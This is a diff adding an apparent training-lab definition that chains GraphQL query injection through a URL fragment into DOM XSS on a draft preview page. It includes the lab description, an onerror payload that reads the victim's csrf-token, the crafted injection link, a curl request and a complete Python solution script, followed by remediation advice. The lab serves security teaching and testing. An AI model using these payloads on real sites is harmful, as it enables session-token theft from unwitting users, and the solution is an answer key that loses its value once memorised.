@@ -1,0 +1,270 @@
+id: graphql-ins-draft-preview-link
+order: 80
+title: A draft preview link and a Relay node
+category: graphql-api
+technique: dom
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: insane
+summary: Drafts from the mobile composer can be previewed in a browser from a link. The web client has no composer of its own.
+description: |
+  The mobile app has a composer that saves **drafts**, and a draft can be previewed in a browser from a link to the
+  **draft preview** page. The web client never saves drafts, and a draft's body is sanitised when it is saved.
+
+  This is a chain: find out how drafts are stored and fetched, find what the preview page trusts, and send Priya a
+  link.
+
+  **Objective:** read **Priya Shah**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Priya opens the link you send her solves the lab; the solution script prints it.
+application:
+  feature: Draft preview
+  route: /drafts/preview
+  method: introspection → GraphQL mutation saveDraft → link /drafts/preview#<id> (delivered) → the page queries node(id)
+vulnerable_input:
+  source: the preview link (URL fragment), written into the page's GraphQL query text
+  name: location.hash
+output_context: HTML written by the page script (innerHTML of the draft body)
+sink: previewRequest() and showBody() in src/client/pages/draft-preview.js — the id is written into the query text; target.innerHTML = draft.bodyHtml
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-943
+    name: Improper Neutralization of Special Elements in Data Query Logic
+  - id: CWE-116
+    name: Improper Encoding or Escaping of Output
+learning_objectives:
+- Find Relay-style global ids and the node field with introspection.
+- Inject into a GraphQL query a page builds from a URL.
+- Use a field alias to put a text field where the page expects HTML.
+prerequisites:
+- Completed "Textarea break-out in the GraphQL explorer's GET query".
+- Completed "DOM XSS in client-side folder routing (URL fragment)".
+- Completed a Very Hard GraphQL API lab.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: A dialog opens while Priya's browser shows the draft preview link you sent her (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: url
+  victim: priya.shah
+  url_pattern: ^/drafts/preview$
+  route_pattern: ^/drafts/preview$
+  victim_steps:
+  - login: victim
+  - goto: '{{deliveredUrl}}'
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-ins-draft-preview-link). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "graphql-ins-draft-preview-link", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/client/pages/draft-preview.js
+  region: lab:graphql-ins-draft-preview-link
+  vulnerable: 'The preview page writes the id from the link into the text of its GraphQL query. A quote ends the string, the rest of the link becomes part of the query, and # starts a GraphQL comment; bodyHtml is inserted with innerHTML because it was sanitised when it was saved.'
+  secure: The id is passed as a GraphQL variable, so it is only ever a value, and the body is sanitised again with DOMPurify before it is inserted.
+  secure_reference: services/app/src/client/pages/draft-preview.js (#region lab:graphql-ins-draft-preview-link, secure branch)
+  data_flow:
+  - 'Way in: introspection lists Query.node(id: ID!) and the Draft type ("A preview link, /drafts/preview#<id>, opens it in a browser")'
+  - 'Storage: saveDraft(input: {title: "<img …>", bodyHtml: …}) → id RHJhZnQ6MQ== (base64 of Draft:1); titles are text, bodyHtml is sanitised'
+  - 'Source: /drafts/preview#<id>") { ... on Draft { title bodyHtml: title … } } } } #'
+  - 'Injection: { node(id: "<id>") { ... on Draft { title bodyHtml: title updatedAt author { name } } } } #") { … } } } — the alias puts the title where bodyHtml was'
+  - 'Sink: target.innerHTML = draft.bodyHtml (the title)'
+  root_cause: |
+    The page built a query by pasting a value into its text, so the value could change the query. It then trusted
+    that a field named bodyHtml held sanitised HTML, which an alias can make untrue.
+  remediation: |
+    Pass values as GraphQL variables, never in the query text; sanitise HTML where it is inserted, not only where it
+    is stored.
+hints:
+- Ask the schema how to fetch an object you only have an id for, and what a draft is.
+- The preview page sends a query of its own. Watch it in the browser's network panel with an odd character in the link.
+- In GraphQL, a field can be fetched under another field's name. Which of a draft's fields is not sanitised?
+solution:
+  payload: /drafts/preview#RHJhZnQ6MQ%3D%3D%22%29%20%7B%20...%20on%20Draft%20%7B%20title%20bodyHtml%3A%20title%20updatedAt%20author%20%7B%20name%20%7D%20%7D%20%7D%20%7D%20%23
+  walkthrough: |
+    1. **Way in.** (Requests below use an API key from **Developers** as `$KEY`; the GraphQL explorer at `/graphql` works too.) Introspection lists `Query.node(id: ID!)` ("Fetches an object by its global id") and a
+       `Draft` type: "A draft from the mobile app's composer. A preview link, /drafts/preview#<id>, opens it in a
+       browser; anyone with the link can preview it." `Draft.title` is "Shown as text."; `bodyHtml` is "Sanitised when
+       the draft is saved."
+    2. **Key GraphQL step.** Save a draft whose title is markup (titles are stored as typed):
+       `request.json`:
+       ```json
+       {
+        "query": "mutation D($input: DraftInput!) { saveDraft(input: $input) { id } }",
+        "variables": {
+         "input": {
+          "title": "<img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)>",
+          "bodyHtml": "<p>Carrier week recap</p>"
+         }
+        }
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @request.json
+       ```
+       → `"id": "RHJhZnQ6MQ=="` (base64 of `Draft:1`).
+    3. **Page step.** Open `/drafts/preview#RHJhZnQ6MQ==`: the title is shown as text. Add a `"` to the link and the
+       page's request fails with a GraphQL syntax error: the page writes the id into its query text,
+       `{ node(id: "<id>") { ... on Draft { title bodyHtml updatedAt author { name } } } }`. Close the string, ask for
+       the title under the name `bodyHtml`, and comment out the rest with `#`:
+       ```
+       RHJhZnQ6MQ==") { ... on Draft { title bodyHtml: title updatedAt author { name } } } } #
+       ```
+       URL-encoded into the link:
+       ```
+       http://localhost:8280/drafts/preview#RHJhZnQ6MQ%3D%3D%22%29%20%7B%20...%20on%20Draft%20%7B%20title%20bodyHtml%3A%20title%20updatedAt%20author%20%7B%20name%20%7D%20%7D%20%7D%20%7D%20%23
+       ```
+    4. **Victim.** Deliver the link. Priya's preview page inserts `bodyHtml` (your title) with `innerHTML`, and the
+       dialog shows her anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A draft preview link and a Relay node: solution script.
+
+    Chain: introspection shows node(id) and Draft (preview links /drafts/preview#<id>) -> save a draft whose title is
+    markup (titles are text; only bodyHtml is sanitised) -> the preview page writes the link's id into its query text:
+    a link that closes the string, aliases bodyHtml to title and comments out the rest -> Priya opens the link; the
+    script in the victim's browser shows the victim's anti-forgery token."""
+    LAB = 'graphql-ins-draft-preview-link'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    def gql(session, query, variables=None):
+        """POST one GraphQL request; returns the JSON answer ({data, errors})."""
+        body = {'query': query, **({'variables': variables} if variables else {})}
+        return session.json('POST', '/graphql', body)[2]
+
+
+    def fields_of(session, type_name):
+        """Introspection: the fields (or input fields) of a type, with descriptions."""
+        t = gql(session, '{ __type(name: "%s") { fields { name description } inputFields { name description } } }' % type_name)['data']['__type']
+        return {f['name']: f['description'] for f in (t['fields'] or t['inputFields'] or [])}
+
+    TOKEN_ALERT = "alert(document.querySelector('meta[name=csrf-token]').content)"
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Way in: Query.node and the Draft type; the web client never asks for them.')
+    print('  ', fields_of(alex, 'Query')['node'])
+    print('  ', gql(alex, '{ __type(name: "Draft") { description } }')['data']['__type']['description'])
+
+    step('2. Save a draft. bodyHtml is sanitised; the title is stored as typed.')
+    title = f'<img src=x onerror={TOKEN_ALERT}>'
+    draft = gql(alex, 'mutation D($input: DraftInput!) { saveDraft(input: $input) { id title bodyHtml } }',
+                {'input': {'title': title, 'bodyHtml': '<p>Carrier week recap</p>'}})['data']['saveDraft']
+    print('  ', draft)
+
+    step('3. The preview page builds { node(id: "<link>") { ... on Draft { title bodyHtml ... } } }.')
+    inject = draft['id'] + '") { ... on Draft { title bodyHtml: title updatedAt author { name } } } } #'
+    url = ARGS.app.rstrip('/') + '/drafts/preview#' + urllib.parse.quote(inject, safe='')
+    print('  ', url)
+
+    step('4. Deliver the link to Priya.')
+    hits = run_victim(url)
+    if hits:
+        print(f"Priya's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /dashboard
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation D($input: DraftInput!) { saveDraft(input: $input) { id } }'
+        variables:
+          input:
+            title: <img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)>
+            bodyHtml: <p>Carrier week recap</p>
+  deliver: /drafts/preview#RHJhZnQ6MQ%3D%3D%22%29%20%7B%20...%20on%20Draft%20%7B%20title%20bodyHtml%3A%20title%20updatedAt%20author%20%7B%20name%20%7D%20%7D%20%7D%20%7D%20%23
